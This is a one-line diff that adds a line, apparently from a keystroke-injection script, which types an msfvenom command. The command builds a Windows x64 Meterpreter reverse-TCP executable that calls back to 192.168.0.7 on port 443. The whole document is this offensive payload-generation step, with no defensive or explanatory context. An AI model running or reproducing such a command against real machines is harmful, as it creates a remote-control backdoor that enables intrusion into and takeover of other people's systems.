@@ -1,0 +1,1 @@
+STRING msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.0.7 LPORT=443 -f exe -o reverse.exe
